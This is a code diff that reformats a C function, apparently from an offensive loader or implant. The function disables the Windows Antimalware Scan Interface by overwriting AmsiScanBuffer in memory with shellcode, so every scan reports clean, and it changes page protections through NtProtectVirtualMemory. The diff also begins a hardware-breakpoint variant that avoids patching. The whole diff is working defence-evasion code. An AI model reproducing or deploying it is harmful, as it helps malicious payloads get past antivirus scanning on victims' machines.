@@ -29,37 +29,31 @@ Result RemoveAMSI(PInstance inst) {
 
     // Write AMSI_RESULT_CLEAN to the sixth argument, return S_OK.
     BYTE patch[] = {
-        0x48, 0x8b, 0x44, 0x24, 0x30,       // mov rax, [rsp+30h]
-        0xc7, 0x00, 0x00, 0x00, 0x00, 0x00, // mov dword ptr [rax], 0
-        0x31, 0xc0,                         // xor eax, eax
-        0xc3                                // ret
+        0x48, 0x8b, 0x44, 0x24, 0x30,        // mov rax, [rsp+30h]
+        0xc7, 0x00, 0x00, 0x00, 0x00, 0x00,  // mov dword ptr [rax], 0
+        0x31, 0xc0,                          // xor eax, eax
+        0xc3                                 // ret
     };
     SIZE_T size = sizeof(patch);
     ULONG old_prot = 0;
     NTSTATUS nt = 0;
     PVOID region = patch_location;
 
-    nt = NtProtectVirtualMemory(
-        xGetCurrentProcess(), &region, &size, PAGE_READWRITE, &old_prot
-    );
+    nt = NtProtectVirtualMemory(xGetCurrentProcess(), &region, &size, PAGE_READWRITE, &old_prot);
     if (nt != 0) return RESULT_NTAPI(nt, "NtProtectVirtualMemory");
 
     mem_cpy(patch_location, patch, sizeof(patch));
 
     region = patch_location;
     size = sizeof(patch);
-    nt = NtProtectVirtualMemory(
-        xGetCurrentProcess(), &region, &size, old_prot, &old_prot
-    );
+    nt = NtProtectVirtualMemory(xGetCurrentProcess(), &region, &size, old_prot, &old_prot);
     if (nt != 0) return RESULT_NTAPI(nt, "NtProtectVirtualMemory");
 
     return RESULT_OK;
 }
 #elif AMSI == AMSI_PATCHLESS
 static LONG CALLBACK AmsiScanBufferHook(PEXCEPTION_POINTERS exception) {
-    if (exception == NULL || exception->ContextRecord == NULL ||
-        exception->ExceptionRecord == NULL ||
-        exception->ExceptionRecord->ExceptionCode != STATUS_SINGLE_STEP) {
+    if (exception == NULL || exception->ContextRecord == NULL || exception->ExceptionRecord == NULL || exception->ExceptionRecord->ExceptionCode != STATUS_SINGLE_STEP) {
         return EXCEPTION_CONTINUE_SEARCH;
     }
 
